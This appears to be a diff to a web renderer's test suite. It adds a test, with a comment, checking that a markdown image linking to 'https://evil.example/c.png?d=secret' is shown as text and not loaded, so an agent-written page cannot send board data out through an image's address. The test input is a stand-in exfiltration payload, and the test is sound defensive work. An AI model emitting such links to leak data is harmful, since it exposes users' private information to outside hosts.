@@ -104,6 +104,14 @@ describe("PageBody", () => {
     expect(html).not.toContain("<script")
   })
 
+  // The board's CSP refuses images from other sites: an agent's page can't send board data out in an image's address.
+  it("names an image from another site, never loads it", () => {
+    const html = render("![chart](https://evil.example/c.png?d=secret)")
+    expect(html).not.toContain("<img")
+    expect(html).not.toContain("data-zoomable")
+    expect(html).toContain("Image: chart (https://evil.example/c.png?d=secret)")
+  })
+
   it("marks the sections a new version changed, in the publisher's color", () => {
     const html = render(REPORT, { version: 2, color: "#7C3AED", ids: ["findings"] })
     expect(html).toMatch(/<section data-section="findings" data-changed="">\s*<span class="page-flash" style="--flash:#7C3AED" aria-hidden="true"><\/span>/)
